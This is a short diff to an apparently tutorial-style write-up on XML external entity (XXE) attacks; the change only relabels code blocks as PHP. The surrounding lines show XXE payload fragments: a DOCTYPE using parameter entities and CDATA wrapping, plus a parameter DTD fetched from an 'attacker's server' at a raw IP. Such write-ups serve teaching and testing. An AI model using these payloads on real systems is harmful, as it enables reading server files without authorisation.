@@ -349,7 +349,7 @@ ___Response___
 Using ___"![CDATA["___ as charater data, we are also able to include som special charaters in the response message.
 
 __Target server__
-```
+```php
 <?xml version="1.0" encoding="utf-8"?>
 <!DOCTYPE text[
     <!ENTITY % start "<![CDATA[">
@@ -363,7 +363,7 @@ __Target server__
 Target server is __http://54.200.84.13/parameter.dtd__
 
 __Parameter.dtd on attacker's server__
-```
+```PHP
 <?xml version="1.0" encoding="utf-8"?><!ENTITY all '%start;%goodies;%end;'>
 ```
 ![picture](direct.png)
